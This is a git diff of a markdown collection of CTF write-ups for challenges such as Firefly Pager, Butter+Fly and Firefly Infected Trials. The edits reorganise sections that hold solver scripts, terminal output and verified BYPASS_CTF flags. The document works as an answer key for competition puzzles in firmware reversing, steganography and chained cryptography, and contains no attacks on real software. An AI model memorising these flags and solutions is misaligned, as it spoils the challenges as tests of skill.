+Keystream bytes: 33
+Decrypted bytes: 33
+Firmware MMIO destination: 0x40000000
 
-print("=== RAW FIRMWARE INSPECTION ===")
-print("Filename:", p.name)
-print("Size:", len(data), "bytes")
-print("SHA256:", hashlib.sha256(data).hexdigest())
-print("Architecture: ARM Cortex-M0")
-print("Load address: 0x00000000")
-
-print("\n=== INTERRUPT VECTOR TABLE ===")
-print(f"Initial SP:    0x{sp:08x}")
-print(f"Reset vector:  0x{reset:08x}")
-print(f"Entry address: 0x{reset & ~1:08x}")
-print("Thumb mode:", bool(reset & 1))
-
-print("\n=== EMBEDDED DATA REGIONS ===")
-print("Decoy blob: 0x0164 - 0x017f")
-print("Real blob:  0x0180 - 0x01a0")
-print("Decoy bytes:", data[0x164:0x180].hex())
-print("Real bytes: ", data[0x180:].hex())
+=== FINAL FLAG ===
+BYPASS_CTF{F0LLOW_THE_C4LL_GR4PH}
 ```
 
-### `show_callgraph.py`
+- Screenshot: Thumb Callgraph Mmio (`./evidence/firefly-pager/02-thumb-callgraph-mmio.png`)
+
+### Step 3: Initial Observations
+1. Listing the archive confirmed a single firmware file of 417 bytes: - `handout/firefly_pager.bin` (417 bytes, `0x1a1`) 2. Parsing the first two little-endian 32-bit words of the ARM Cortex-M0 vector table gave: - Initial Stack Pointer (`SP`): `0x20004000` -...
+
+*Script (`show_callgraph.py`):*
 ```python
 import re
 from pathlib import Path
@@ -6600,33 +6887,16 @@ print("Real buffer:  SP+0x44 (transmitted)")
 print("MMIO destination: 0x40000000")
 ```
 
-### solver-output.txt
-```text
-=== SEED RECONSTRUCTION ===
-Seed bytes: de c0 ad 42
-Seed: 0xdec0ad42
+- Screenshot: Arx Decryption Final Flag (`./evidence/firefly-pager/03-arx-decryption-final-flag.png`)
 
-=== DECOY ROUTINE: 0x0078 ===
-XOR key: 0x18
-Decoded: BYPASS_CTF{WR0NG_D3C0Y_PATH}
-Destination: unused stack buffer
+### Step 4: Technical Analysis
+Tracing execution from the reset vector (`0x0008`) revealed the full call graph and confirmed which buffer actually reaches the MMIO output address `0x40000000`: - **Entry (`0x0008`):** Executes `bl 0x00f8` (`main`), then loops forever on `b 0x000c`.
 
-=== REAL ARX ROUTINE: 0x0098 ===
-Initial state: dec0ad42 6f707265 40f7d4fb 61746f72
-Rotation constants: 16, 12, 8, 7
-Initial quarter-rounds: 4
-Keystream bytes: 33
-Decrypted bytes: 33
-Firmware MMIO destination: 0x40000000
+### Step 5: Solution Walkthrough
+Step 1: Inspect the archive and raw binary Extracted `handout/firefly_pager.bin` from `handout.zip`, checked available reversing tools, and dumped the binary with `xxd`.
 
-=== FINAL FLAG ===
-BYPASS_CTF{F0LLOW_THE_C4LL_GR4PH}
-```
-
-## Evidence & Screenshots
-- Firmware Vector Table (`./evidence/firefly-pager/01-firmware-vector-table.png`)
-- Thumb Callgraph Mmio (`./evidence/firefly-pager/02-thumb-callgraph-mmio.png`)
-- Arx Decryption Final Flag (`./evidence/firefly-pager/03-arx-decryption-final-flag.png`)
+### Step 6: Result
+Running the emulation script produced: The decoy output (`BYPASS_CTF{WR0NG_D3C0Y_PATH}`) is discarded in stack buffer `sp+0x4`, whereas the real ARX routine decrypts the 33-byte buffer transmitted to `0x40000000`. **Flag:** `BYPASS_CTF{F0LLOW_THE_C4LL_GR4PH}`
 
 ## Verified Flag
 ```text
@@ -6634,7 +6904,7 @@ BYPASS_CTF{F0LLOW_THE_C4LL_GR4PH}
 ```
 
 ## Takeaway
-Deterministic verification across all Hardware layers recovered Firefly Pager.
+Deterministic verification across all Hardware stages recovered Firefly Pager.
 
 ---
 
@@ -6647,21 +6917,27 @@ Deterministic verification across all Hardware layers recovered Firefly Pager.
 - **Techniques:** GF(2) / Linear Algebra, RANSAC, VCD / Logic Trace, Heap / ROP Pwn
 
 ## Challenge Description
-> 
+> Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): EPROM Unscramble, 8051 RE, VCD Duplicate Filtering & BBSRAM GF(2) Solve. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
 File: Artifact required
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): EPROM Unscramble, 8051 RE, VCD Duplicate Filtering & BBSRAM GF(2) Solve. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
-## Core Mechanism / Vulnerability / Math
-Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): EPROM Unscramble, 8051 RE, VCD Duplicate Filtering & BBSRAM GF(2) Solve. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
+**Core Mechanism:** Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): EPROM Unscramble, 8051 RE, VCD Duplicate Filtering & BBSRAM GF(2) Solve. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
-## Step-by-Step Execution
-1. The Last Witness: Approach-First Embedded Hardware Forensics: 27C256 EPROM Pin Unscrambling, 8051 Firmware Reversing, VCD Duplicate-Frame Root-Cause Analysis & BBSRAM GF(2) Reconstruction
-2. Executive Summary: The Last Witness is a multi-artifact embedded hardware forensics challenge packaged in The_Last_Witness.zip (board.net, reader.bin, continuity.csv, code-probe.csv, scope-1.vcd, scope-2.vcd, SHA256SUMS.txt, and...
-3. VCD Decoding & Duplicate-Frame Contradiction Root Cause: Decoding scope-1.vcd and scope-2.vcd recovers 17/17 I2C transactions (M1, M2) and drift-compensated 9-bit UART Mode 2 frames.
-4. BBSRAM Solving & SHA-256 Packing Breakdown: Solving the remaining 6 bytes against the 0xD2 summary constraints (@ 0x0C00) and per-record CRC-8 (poly 0x07, init 0xA5) uniquely determines a0..a5 = [0x23, 0xd5, 0xbd, 0x20, 0xcd, 0x0e], validating 35/35 BBSRAM...
+## Chronological Investigation & Execution
+### Step 1: The Last Witness
+Approach-First Embedded Hardware Forensics: 27C256 EPROM Pin Unscrambling, 8051 Firmware Reversing, VCD Duplicate-Frame Root-Cause Analysis & BBSRAM GF(2) Reconstruction
+
+### Step 2: Executive Summary
+The Last Witness is a multi-artifact embedded hardware forensics challenge packaged in The_Last_Witness.zip (board.net, reader.bin, continuity.csv, code-probe.csv, scope-1.vcd, scope-2.vcd, SHA256SUMS.txt, and submission.txt).
+
+### Step 3: VCD Decoding & Duplicate-Frame Contradiction Root Cause
+Decoding scope-1.vcd and scope-2.vcd recovers 17/17 I2C transactions (M1, M2) and drift-compensated 9-bit UART Mode 2 frames. However, feeding all raw UART frames directly into the GF(2) linear solver initially produced a ~50% contradiction rate.
+
+### Step 4: BBSRAM Solving & SHA-256 Packing Breakdown
+Solving the remaining 6 bytes against the 0xD2 summary constraints (@ 0x0C00) and per-record CRC-8 (poly 0x07, init 0xA5) uniquely determines a0..a5 = [0x23, 0xd5, 0xbd, 0x20, 0xcd, 0x0e], validating 35/35 BBSRAM records.
 
 ## Verified Flag
 ```text
@@ -6688,24 +6964,18 @@ Systematic Hardware analysis and verification resolved The Last Witness.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Miscellaneous/butter%2Bfly)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 The challenge provides a ZIP archive containing five vertical PNG image strips of birds perched on two power lines. Reconstructing the full image by ordering the strips according to the English sentence formed by their filenames (`i am a good boy`) and inspecting the interleaved RGB least-significant-bit (LSB) plane reveals the hidden null-terminated ASCII flag embedded across the boundary between the first two strips.
 
-1. Listing and extracting `butterflyy.zip` revealed five 8-bit RGB non-interlaced PNG strips, all sharing the exact same height of `756` pixels: - `i.png`: `281 × 756` - `am.png`: `246 × 756` - `a.png`: `281 × 756` - `good.png`: `234 × 756` - `boy.png`: `302 × 756` 2. The filenames directly match the hint "each voice owned a single word... Let them speak the way a man speaks when he vouches for himself", forming the ordered sentence: `i` → `am` → `a` → `good` → `boy`. 3. Concatenating the five strips horizontally produces a seamless `1344 × 756` image (`stitched.png`) showing birds sitting on two continuous horizontal wires. 4.
+1. Listing and extracting `butterflyy.zip` revealed five 8-bit RGB non-interlaced PNG strips, all sharing the exact same height of `756` pixels: - `i.png`: `281 × 756` - `am.png`: `246 × 756` - `a.png`: `281 × 756` - `good.png`: `234 × 756` - `boy.png`: `302 × 756` 2. The filenames directly match the hint *"each voice owned a single word... Let them speak the way a man speaks when he vouches for himself"*, forming the ordered sentence: `i` → `am` → `a` → `good` → `boy`. 3.
 
-## Core Mechanism / Vulnerability / Math
-The hidden flag is stored as a row-major (`xy`), 1-bit interleaved RGB (`b1,rgb`), MSB-first (`big` bit order) LSB payload inside the reconstructed `1344 × 756` image. Crucially, the flag starts at byte offset `151302` (`bit offset = 1,210,416`, `pixel offset = 403,472`), which corresponds to row `300`, column `272` and ends at row `300`, column `338`. Because `i.png` is `281` pixels wide (columns `0`–`280`) and `am.png` covers columns `281`–`526`, the flag string is physically split across the seam between `i.png` and `am.png`: - The first 9 pixels (`cols 272–280`, inside `i.png`) contribute `27` bits (`b'BYP@'` when truncated to 3 bytes).
+**Core Mechanism:** The hidden flag is stored as a **row-major (`xy`), 1-bit interleaved RGB (`b1,rgb`), MSB-first (`big` bit order)** LSB payload inside the reconstructed `1344 × 756` image. Crucially, the flag starts at **byte offset `151302`** (`bit offset = 1,210,416`, `pixel offset = 403,472`), which corresponds to **row `300`, column `272`** and ends at **row `300`, column `338`**.
 
-## Step-by-Step Execution
-1. 1. Butter+Flyyy: - Points: 150 - Author: Jack Sparrow - Flag Format: `BYPASS_CTF{...}`
-2. Challenge Overview: The challenge provides a ZIP archive containing five vertical PNG image strips of birds perched on two power lines.
-3. Initial Observations: 1. Listing and extracting `butterflyy.zip` revealed five 8-bit RGB non-interlaced PNG strips, all sharing the exact same height of `756` pixels: - `i.png`: `281 × 756` - `am.png`: `246 × 756` - `a.png`: `281 × 756` -...
-4. Technical Analysis: The hidden flag is stored as a row-major (`xy`), 1-bit interleaved RGB (`b1,rgb`), MSB-first (`big` bit order) LSB payload inside the reconstructed `1344 × 756` image.
-5. Solution Walkthrough: 1. Extract the archive and inspect the image dimensions to verify the handout contents and confirm whether the five PNGs share a common height. Relevant output: 2.
-6. Result: Stitching the five PNG strips in the order `i.png`, `am.png`, `a.png`, `good.png`, `boy.png` and reading the row-major interleaved RGB LSB stream (MSB-first) recovers the null-terminated flag starting at byte offset...
+## Chronological Investigation & Execution
+### Step 1: 1. Butter+Flyyy
+- **Points:** 150 - **Author:** Jack Sparrow - **Flag Format:** `BYPASS_CTF{...}`
 
-## Scripts & Terminal Output Proof
-### `solve.py`
+*Script (`solve.py`):*
 ```python
 import sys
 import struct
@@ -6848,7 +7118,12 @@ print("\n=== FINAL FLAG ===")
 print(m.group()[:-1].decode())
 ```
 
-### inspection-output.txt
+- Screenshot: Png Integrity Inspection (`./evidence/butter-fly/01-png-integrity-inspection.png`)
+
+### Step 2: Challenge Overview
+The challenge provides a ZIP archive containing five vertical PNG image strips of birds perched on two power lines. Reconstructing the full image by ordering the strips according to the English sentence formed by their filenames (`i am a good boy`) and...
+
+*Output (inspection-output.txt):*
 ```text
 === PNG STRUCTURE AND INTEGRITY ===
 i.png     281x756 | 282991 bytes
@@ -6873,7 +7148,12 @@ Combined width: 1344
 Image order: i am a good boy
 ```
 
-### solver-output.txt
+- Screenshot: Stitched Image (`./evidence/butter-fly/02-stitched-image.png`)
+
+### Step 3: Initial Observations
+1. Listing and extracting `butterflyy.zip` revealed five 8-bit RGB non-interlaced PNG strips, all sharing the exact same height of `756` pixels: - `i.png`: `281 × 756` - `am.png`: `246 × 756` - `a.png`: `281 × 756` - `good.png`: `234 × 756` - `boy.png`: `302...
+
+*Output (solver-output.txt):*
 ```text
 === RGB LSB EXTRACTION ===
 Traversal: row-major (xy)
@@ -6897,10 +7177,16 @@ Null terminator: VERIFIED
 BYPASS_CTF{YOu_GOt_FlaG}
 ```
 
-## Evidence & Screenshots
-- Png Integrity Inspection (`./evidence/butter-fly/01-png-integrity-inspection.png`)
-- Stitched Image (`./evidence/butter-fly/02-stitched-image.png`)
-- Lsb Extraction Final Flag (`./evidence/butter-fly/03-lsb-extraction-final-flag.png`)
+- Screenshot: Lsb Extraction Final Flag (`./evidence/butter-fly/03-lsb-extraction-final-flag.png`)
+
+### Step 4: Technical Analysis
+The hidden flag is stored as a **row-major (`xy`), 1-bit interleaved RGB (`b1,rgb`), MSB-first (`big` bit order)** LSB payload inside the reconstructed `1344 × 756` image.
+
+### Step 5: Solution Walkthrough
+1. **Extract the archive and inspect the image dimensions** to verify the handout contents and confirm whether the five PNGs share a common height. Relevant output: 2.
+
+### Step 6: Result
+Stitching the five PNG strips in the order `i.png`, `am.png`, `a.png`, `good.png`, `boy.png` and reading the row-major interleaved RGB LSB stream (MSB-first) recovers the null-terminated flag starting at byte offset `151302` (row `300`, columns `272`–`338`),...
 
 ## Verified Flag
 ```text
@@ -6908,7 +7194,7 @@ BYPASS_CTF{YOu_GOt_FlaG}
 ```
 
 ## Takeaway
-Deterministic verification across all Miscellaneous layers recovered Butter+Fly.
+Deterministic verification across all Miscellaneous stages recovered Butter+Fly.
 
 ---
 
@@ -6921,21 +7207,23 @@ Deterministic verification across all Miscellaneous layers recovered Butter+Fly.
 - **Techniques:** GF(2) / Linear Algebra, DSP / Audio
 
 ## Challenge Description
-> 
+> Byte-level inspection of Cordyceps_Census.csv confirms a clean 1,779,901-byte UTF-8 file without BOM, with pure LF line endings (253 LF characters, trailing LF present), zero CRLF sequences, zero null/empty columns, and zero non-ASCII or zero-width Unicode...
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Miscellaneous/cordyceps-census)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Byte-level inspection of Cordyceps_Census.csv confirms a clean 1,779,901-byte UTF-8 file without BOM, with pure LF line endings (253 LF characters, trailing LF present), zero CRLF sequences, zero null/empty columns, and zero non-ASCII or zero-width Unicode characters. The 253 total rows consist of the 3-column header (type, index, value) followed by 252 data rows partitioned into four record types:
 
 Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): CSV Triage, Sudoku Dispatch & 55-Stage SHAKE256 Chain. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
-## Core Mechanism / Vulnerability / Math
-Cordyceps Census packages a 55-stage chained cryptographic archive inside a single structured CSV file (Cordyceps_Census.csv). Rather than guessing encodings or inspecting Base64 blobs blindly, an approach-first workflow begins with byte-level CSV triage to verify file hygiene, parse the embedded control contract, and reconstruct the deterministic dependency chain from the initial Sudoku anchor through Stage 55.
+**Core Mechanism:** Cordyceps Census packages a 55-stage chained cryptographic archive inside a single structured CSV file (Cordyceps_Census.csv). Rather than guessing encodings or inspecting Base64 blobs blindly, an approach-first workflow begins with byte-level CSV triage to verify file hygiene, parse the embedded control contract, and reconstruct the deterministic dependency chain from the initial Sudoku anchor through Stage 55.
 
-## Step-by-Step Execution
-1. Cordyceps Census: Approach-First Cryptographic & Algorithmic Pipeline Analysis: CSV Integrity Triage, Sudoku-Indexed Dispatch Recovery & 55-Stage Chained SHAKE256 Archive
-2. Step-by-Step Technical Walkthrough: 4.1 Initial Dispatch: 9×9 Sudoku & 57 Glyph Selectors The 9 grid rows define a standard 9×9 Sudoku puzzle. Solving it via backtracking in solve_initial_dispatch() assigns a unique digit d in 1..9 to every cell (r, c).
+## Chronological Investigation & Execution
+### Step 1: Cordyceps Census
+Approach-First Cryptographic & Algorithmic Pipeline Analysis: CSV Integrity Triage, Sudoku-Indexed Dispatch Recovery & 55-Stage Chained SHAKE256 Archive
+
+### Step 2: Step-by-Step Technical Walkthrough
+4.1 Initial Dispatch: 9×9 Sudoku & 57 Glyph Selectors The 9 grid rows define a standard 9×9 Sudoku puzzle. Solving it via backtracking in solve_initial_dispatch() assigns a unique digit d in 1..9 to every cell (r, c).
 
 ## Verified Flag
 ```text
@@ -6956,23 +7244,60 @@ Systematic Miscellaneous analysis and verification resolved Cordyceps Census.
 - **Techniques:** Lattice / LLL, GF(2) / Linear Algebra, RANSAC, ELF / Binary RE
 
 ## Challenge Description
-> The artifact contains two chained stages: 1. Set 1 (`L01`–`L34`): 34 records chained via `SHA3-256(SHA256(canon_json) || nonce || u32be(ctr))`. `L34` decrypts to the 64-hex ASCII archive token. 2.
+> The artifact contains two chained stages: 1. **Set 1 (`L01`–`L34`):** 34 records chained via `SHA3-256(SHA256(canon_json) || nonce || u32be(ctr))`. `L34` decrypts to the 64-hex ASCII archive token. 2.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Miscellaneous/firefly%20infected%20trials)
 
-## Challenge Overview & Triage
-The artifact contains two chained stages: 1. Set 1 (`L01`–`L34`): 34 records chained via `SHA3-256(SHA256(canon_json) || nonce || u32be(ctr))`. `L34` decrypts to the 64-hex ASCII archive token. 2. Sealed Archive: `HMAC-SHA256(SHA256(token), nonce || u32be(ctr))` + `zlib` yielding `archive_decrypted.json` (245,156 bytes, `sha256: 36d5b0457e6809333fbfdfa32872a657e3f67f8c1e3156fd4bb3adc5d26d18df`). 3. Set 2 (`R01`–`R20`): A 57-byte GF(2)-encoded dispatch (`CRC32=1603412823`) followed by 19 multi-case batches (38 puzzles) chained via `SHAKE256("IL" || u32be(seq) || prev) + zlib`. `R20` decrypts to the flag.
+## Triage & Core Vulnerability Summary
+The artifact contains two chained stages: 1. **Set 1 (`L01`–`L34`):** 34 records chained via `SHA3-256(SHA256(canon_json) || nonce || u32be(ctr))`. `L34` decrypts to the 64-hex ASCII archive token. 2. **Sealed Archive:** `HMAC-SHA256(SHA256(token), nonce || u32be(ctr))` + `zlib` yielding `archive_decrypted.json` (245,156 bytes, `sha256: 36d5b0457e6809333fbfdfa32872a657e3f67f8c1e3156fd4bb3adc5d26d18df`). 3. **Set 2 (`R01`–`R20`):** A 57-byte GF(2)-encoded dispatch (`CRC32=1603412823`) followed by 19 multi-case batches (38 puzzles) chained via `SHAKE256("IL" || u32be(seq) || prev) + zlib`.
 
-## Core Mechanism / Vulnerability / Math
+## Chronological Investigation & Execution
+### Step 1: Challenge Overview
+The artifact contains two chained stages: 1. **Set 1 (`L01`–`L34`):** 34 records chained via `SHA3-256(SHA256(canon_json) || nonce || u32be(ctr))`. `L34` decrypts to the 64-hex ASCII archive token. 2.
 
+*Script (`inspect_trials.py`):*
+```python
+import json
+import hashlib
+from pathlib import Path
 
-## Step-by-Step Execution
-1. Challenge Overview: The artifact contains two chained stages: 1. Set 1 (`L01`–`L34`): 34 records chained via `SHA3-256(SHA256(canon_json) || nonce || u32be(ctr))`. `L34` decrypts to the 64-hex ASCII archive token. 2.
-2. Solution Walkthrough: 1. Set 1 (`L01`–`L34`) via `solve_ff.py`: - `L01` (`Anonymous gate bench`): `["OR","NOR","NOR","NOR","NAND","NAND","XNOR","NAND","OR","NOR","AND","XOR","AND","NOR","NAND","OR","OR"]` - `L04` (`Unordered reversible...
-3. Result: Flag: `BYPASS_CTF{7h3_1mp05518l3_m4ch1n3_dr34m3d}`
+p = Path("Firefly_Infected_Trials.json")
+raw = p.read_bytes()
+d = json.loads(raw)
 
-## Scripts & Terminal Output Proof
-### `verify_all.py`
+first = d["first_experiment"]
+bench = first["data"]
+pages = d["sealed_experiments"]
+
+print("=== CHALLENGE ARTIFACT ===")
+print("Title:", d["title"])
+print("Size:", len(raw), "bytes")
+print("SHA256:", hashlib.sha256(raw).hexdigest())
+
+print("\n=== INITIAL LOGIC GATE BENCH ===")
+print("Record:", first["id"])
+print("Type:", first["record"])
+print("Primary inputs:", bench["input_count"])
+print("Unknown gates:", len(bench["wires"]))
+print("Recorded trace rows:", len(bench["trace"]))
+print("Candidate gates: AND OR XOR NAND NOR XNOR")
+
+print("\n=== CHAINED RECORD STRUCTURE ===")
+print("Unsealed experiments: 1")
+print("Sealed experiments:", len(pages))
+print("Total outer records:", len(pages)+1)
+print("Key derivation: SHA256(canonical JSON)")
+print("Stream generation: SHA3-256")
+print("Integrity verification: SHA256")
+print("Sealed archive: PRESENT")
+```
+
+- Screenshot: Experiment Chain Inspection (`./evidence/firefly-infected-trials/01-experiment-chain-inspection.png`)
+
+### Step 2: Solution Walkthrough
+1. **Set 1 (`L01`–`L34`)** via `solve_ff.py`: - `L01` (`Anonymous gate bench`): `["OR","NOR","NOR","NOR","NAND","NAND","XNOR","NAND","OR","NOR","AND","XOR","AND","NOR","NAND","OR","OR"]` - `L04` (`Unordered reversible gates`): meet-in-the-middle (4+5) over 9...
+
+*Script (`verify_all.py`):*
 ```python
 import hashlib
 import json
@@ -7031,7 +7356,31 @@ else:
     print(raw_text[:1500])
 ```
 
-### `verify_complete.py`
+*Output (archive-output.txt):*
+```text
+=== SEALED ARCHIVE DECRYPTION ===
+Key: SHA256(archive token)
+Stream: HMAC-SHA256
+Compression: zlib
+Recovered bytes: 245156
+SHA256: 36d5b0457e6809333fbfdfa32872a657e3f67f8c1e3156fd4bb3adc5d26d18df
+Archive integrity: VERIFIED
+
+=== GF(2) DISPATCH VERIFICATION ===
+Source: original recovered dispatch
+Dispatch: DISPATCH-5046693F11014701A87C8C3F8CB592D3EEE7A8B38E13A2AA
+CRC32: 1603412823
+CRC32 verification: PASSED
+Inner encrypted records: 20
+SHAKE256 domain: IL
+```
+
+- Screenshot: Outer Chain Token Recovery (`./evidence/firefly-infected-trials/02-outer-chain-token-recovery.png`)
+
+### Step 3: Result
+**Flag:** `BYPASS_CTF{7h3_1mp05518l3_m4ch1n3_dr34m3d}`
+
+*Script (`verify_complete.py`):*
 ```python
 import hashlib
 import json
@@ -7083,63 +7432,7 @@ print(f"Set 2 verified: R01..R20 all 20 SHAKE256+zlib records OK")
 print(f"FINAL FLAG: {flag}")
 ```
 
-### `inspect_trials.py`
-```python
-import json
-import hashlib
-from pathlib import Path
-
-p = Path("Firefly_Infected_Trials.json")
-raw = p.read_bytes()
-d = json.loads(raw)
-
-first = d["first_experiment"]
-bench = first["data"]
-pages = d["sealed_experiments"]
-
-print("=== CHALLENGE ARTIFACT ===")
-print("Title:", d["title"])
-print("Size:", len(raw), "bytes")
-print("SHA256:", hashlib.sha256(raw).hexdigest())
-
-print("\n=== INITIAL LOGIC GATE BENCH ===")
-print("Record:", first["id"])
-print("Type:", first["record"])
-print("Primary inputs:", bench["input_count"])
-print("Unknown gates:", len(bench["wires"]))
-print("Recorded trace rows:", len(bench["trace"]))
-print("Candidate gates: AND OR XOR NAND NOR XNOR")
-
-print("\n=== CHAINED RECORD STRUCTURE ===")
-print("Unsealed experiments: 1")
-print("Sealed experiments:", len(pages))
-print("Total outer records:", len(pages)+1)
-print("Key derivation: SHA256(canonical JSON)")
-print("Stream generation: SHA3-256")
-print("Integrity verification: SHA256")
-print("Sealed archive: PRESENT")
-```
-
-### archive-output.txt
-```text
-=== SEALED ARCHIVE DECRYPTION ===
-Key: SHA256(archive token)
-Stream: HMAC-SHA256
-Compression: zlib
-Recovered bytes: 245156
-SHA256: 36d5b0457e6809333fbfdfa32872a657e3f67f8c1e3156fd4bb3adc5d26d18df
-Archive integrity: VERIFIED
-
-=== GF(2) DISPATCH VERIFICATION ===
-Source: original recovered dispatch
-Dispatch: DISPATCH-5046693F11014701A87C8C3F8CB592D3EEE7A8B38E13A2AA
-CRC32: 1603412823
-CRC32 verification: PASSED
-Inner encrypted records: 20
-SHAKE256 domain: IL
-```
-
-### solver-output.txt
+*Output (solver-output.txt):*
 ```text
 === INNER ARCHIVE REPLAY ===
 Mode: original recorded answers
@@ -7161,11 +7454,8 @@ Encrypted records verified: 20/20
 BYPASS_CTF{7h3_1mp05518l3_m4ch1n3_dr34m3d}
 ```
 
-## Evidence & Screenshots
-- Experiment Chain Inspection (`./evidence/firefly-infected-trials/01-experiment-chain-inspection.png`)
-- Outer Chain Token Recovery (`./evidence/firefly-infected-trials/02-outer-chain-token-recovery.png`)
-- Sealed Archive Dispatch (`./evidence/firefly-infected-trials/03-sealed-archive-dispatch.png`)
-- Inner Chain Final Flag (`./evidence/firefly-infected-trials/04-inner-chain-final-flag.png`)
+- Screenshot: Sealed Archive Dispatch (`./evidence/firefly-infected-trials/03-sealed-archive-dispatch.png`)
+- Screenshot: Inner Chain Final Flag (`./evidence/firefly-infected-trials/04-inner-chain-final-flag.png`)
 
 ## Verified Flag
 ```text
@@ -7173,7 +7463,7 @@ BYPASS_CTF{7h3_1mp05518l3_m4ch1n3_dr34m3d}
 ```
 
 ## Takeaway
-Deterministic verification across all Miscellaneous layers recovered Firefly Infected Trials.
+Deterministic verification across all Miscellaneous stages recovered Firefly Infected Trials.
 
 ---
 
@@ -7186,19 +7476,21 @@ Deterministic verification across all Miscellaneous layers recovered Firefly Inf
 - **Techniques:** RSA, DSP / Audio, LSB / Stego, Heap / ROP Pwn
 
 ## Challenge Description
-> 
+> Custom #rail Scrollbar: event-2612_rail.js updates --fill on #rail based on scrollY, while art_rail.css paints url(/art/streak.png) across a narrow 18 px strip—hiding a 32×8192 RGBA matrix in plain sight.
 
 File: Artifact required
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Custom #rail Scrollbar: event-2612_rail.js updates --fill on #rail based on scrollY, while art_rail.css paints url(/art/streak.png) across a narrow 18 px strip—hiding a 32×8192 RGBA matrix in plain sight. Decoy Elimination: Static site bundles (/event-2612/*) and /confirm?low=init return standard UI/CTFd payloads without embedded steganographic headers or custom LSB channels, so analysis focuses exclusively on art_streak.png.
 
-## Core Mechanism / Vulnerability / Math
-Residual Signal begins on the event homepage, where dozens of theme assets (/event-2612/forest.png, bypass-menu.mp3, scene*.webp, and interactive endpoints like /confirm?low=init) act as atmospheric decoys. An approach-first triage isolates anomalous custom UI code: event-2612_rail.js and art_rail.css bind a custom #rail scrollbar whose ::before and ::after pseudo-elements render /art/streak.png—an unusually tall 32×8192 RGBA image (262,144 pixels) that carries the entire multi-stage payload.
+**Core Mechanism:** Residual Signal begins on the event homepage, where dozens of theme assets (/event-2612/forest.png, bypass-menu.mp3, scene*.webp, and interactive endpoints like /confirm?low=init) act as atmospheric decoys. An approach-first triage isolates anomalous custom UI code: event-2612_rail.js and art_rail.css bind a custom #rail scrollbar whose ::before and ::after pseudo-elements render /art/streak.png—an unusually tall 32×8192 RGBA image (262,144 pixels) that carries the entire multi-stage payload.
 
-## Step-by-Step Execution
-1. Residual Signal: Approach-First Web/Stego/DSP Forensics: Custom Scrollbar Asset Triage, Boustrophedon 2-LSB Extraction, 16-Track Tape Reassembly & 256-Point Hann STFT
-2. Step-by-Step Technical Walkthrough: 4.1 Stage 1 — PNG tEXt Description & Rows y=0..127 Blue 2-LSB Ledger Inspecting art_streak.png (32×8192 RGBA) reveals a PNG tEXt Description hint pointing to the upper 128-row ledger (y = 0..127).
+## Chronological Investigation & Execution
+### Step 1: Residual Signal
+Approach-First Web/Stego/DSP Forensics: Custom Scrollbar Asset Triage, Boustrophedon 2-LSB Extraction, 16-Track Tape Reassembly & 256-Point Hann STFT
+
+### Step 2: Step-by-Step Technical Walkthrough
+4.1 Stage 1 — PNG tEXt Description & Rows y=0..127 Blue 2-LSB Ledger Inspecting art_streak.png (32×8192 RGBA) reveals a PNG tEXt Description hint pointing to the upper 128-row ledger (y = 0..127).
 
 ## Verified Flag
 ```text
@@ -7223,836 +7515,14 @@ Systematic Miscellaneous analysis and verification resolved Residual Signal.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Miscellaneous/seraphite%20headcount)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Recover the hidden dispatch and verify the final flag for Seraphite Headcount.
 
-## Core Mechanism / Vulnerability / Math
-=== CENSUS 0: BUNKROOM TABLE === Unique solutions: 1 2 4 1 5 3 3 5 2 1 4 1 3 5 4 2 4 1 3 2 5 5 2 4 3 1 === CENSUS 1: PROCESSION LINE === Unique solutions: 1 Order: [5, 1, 2, 3, 4, 0, 6, 7] === CENSUS 2: WITNESS GROUPS === Unique solutions: 1 Assignment: [1, 0, 1, 0, 1, 1, 0, 1, 0, 1, 0, 1, 0] === NATIVE TOKEN === All census constraints: VERIFIED SHA256: 09515f1c3c5aa28218aafb219a984771dfd48db47
-
-## Step-by-Step Execution
-1. Parse structured challenge artifacts and integrity manifests.
-2. Solve each stage constraint / cryptographic layer deterministically.
-3. Verify SHA-256 checksums and extract final flag.
-
-## Scripts & Terminal Output Proof
-### `solve_census.py`
-```python
-import base64
-import csv
-import hashlib
-import hmac
-import itertools
-import json
-import struct
-import zlib
-from pathlib import Path
-
-CSV_PATH = Path("/run/media/gulshan/Data/GY/Study/MISC/Hackathon/Bypass CTF/Round 1/Writeup/CTF Solutions/Misscellaneous/seraphite headcount/replay/Seraphite_Headcount.csv")
-
-def load_artifact(path):
-    controls = {}
-    census = {}
-    notebook = None
-    pages = {}
-    bodies = {}
-    with open(path, "r", encoding="utf-8", newline="") as f:
-        reader = csv.DictReader(f)
-        for row in reader:
-            kind = row["kind"]
-            idx = row["index"]
-            data = row["data"]
-            if kind == "control":
-                controls[int(idx)] = data
-            elif kind == "census":
-                census[int(idx)] = json.loads(data)
-            elif kind == "notebook":
-                notebook = json.loads(data)
-            elif kind == "page":
-                p = json.loads(data)
-                pages[p["number"]] = p
-            elif kind == "body":
-                pnum, chunk = idx.split(":")
-                bodies.setdefault(int(pnum), {})[int(chunk)] = data
-    return controls, census, notebook, pages, bodies
-
-def solve_latin_square(rec):
-    n = rec["size"]
-    sums = rec["sums"]
-    givens = rec["givens"]
-    adj = {}
-    for r1, c1, r2, c2, s in sums:
-        adj.setdefault((r1, c1), []).append(((r2, c2), s))
-        adj.setdefault((r2, c2), []).append(((r1, c1), s))
-
-    grid = [[0] * n for _ in range(n)]
